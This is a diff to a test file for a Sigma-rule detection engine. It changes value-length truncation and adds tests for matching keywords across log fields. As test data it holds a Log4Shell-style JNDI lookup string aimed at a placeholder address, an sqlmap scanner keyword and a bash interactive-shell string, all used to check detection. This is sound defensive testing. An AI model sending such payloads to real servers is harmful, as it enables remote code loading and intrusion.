@@ -1,3 +1,4 @@
+import { MAX_MESSAGE_LENGTH } from '@centinela/shared';
 import { describe, expect, it } from 'vitest';
 import { UnsupportedRuleError } from '../../src/detection/errors.js';
 import { compileDetection } from '../../src/detection/sigma/compile.js';
@@ -122,10 +123,10 @@ describe('plain values', () => {
     expect(fieldMatches('LogonId', ['0x3e7', null], { fields: { LogonId: '0x1' } })).toBe(false);
   });
 
-  it('look only at the first 8,192 characters of a value', () => {
-    const value = `${'a'.repeat(9000)}needle`;
-    expect(fieldMatches('CommandLine|contains', 'needle', cmd(value))).toBe(false);
-    expect(fieldMatches('CommandLine|contains', 'needle', cmd(`needle${value}`))).toBe(true);
+  it('look only at the first 32,767 characters of a value (S70)', () => {
+    const behind = (letters: number) => cmd(`${'a'.repeat(letters)}needle`);
+    expect(fieldMatches('CommandLine|contains', 'needle', behind(32_767 - 6))).toBe(true);
+    expect(fieldMatches('CommandLine|contains', 'needle', behind(32_767 - 5))).toBe(false);
   });
 });
 
@@ -663,6 +664,28 @@ describe('keywords', () => {
       true,
     );
     expect(matches(detection, { message: 'bash -c /bin/bash -i' })).toBe(false);
+  });
+
+  it('search the fields too when only the beginning of the line is kept (S70)', () => {
+    const detection = {
+      keywords: { '|all': ['jndi:ldap', 'sqlmap'] },
+      condition: 'keywords',
+    };
+    const fields = { 'cs-user-agent': '${jndi:ldap://203.0.113.9/a}', 'cs-referer': 'sqlmap' };
+    const line = 'x'.repeat(MAX_MESSAGE_LENGTH);
+    expect(matches(detection, { message: line, fields })).toBe(true);
+    // A line that is whole says it all, and what a field says besides was not in it.
+    expect(matches(detection, { message: line.slice(1), fields })).toBe(false);
+    expect(matches(detection, { message: line, fields: { 'cs-referer': 'sqlmap' } })).toBe(false);
+  });
+
+  it('say the same whatever the order of the fields is, which PostgreSQL changes (S70)', () => {
+    const detection = { keywords: ['one*two'], condition: 'keywords' };
+    const message = 'x'.repeat(MAX_MESSAGE_LENGTH);
+    expect(matches(detection, { message, fields: { a: 'one', b: 'two' } })).toBe(true);
+    expect(matches(detection, { message, fields: { b: 'two', a: 'one' } })).toBe(true);
+    expect(matches(detection, { message, fields: { b: 'one', a: 'two' } })).toBe(false);
+    expect(matches(detection, { message, fields: { a: 'two', b: 'one' } })).toBe(false);
   });
 
   it('accept a single keyword and numbers', () => {
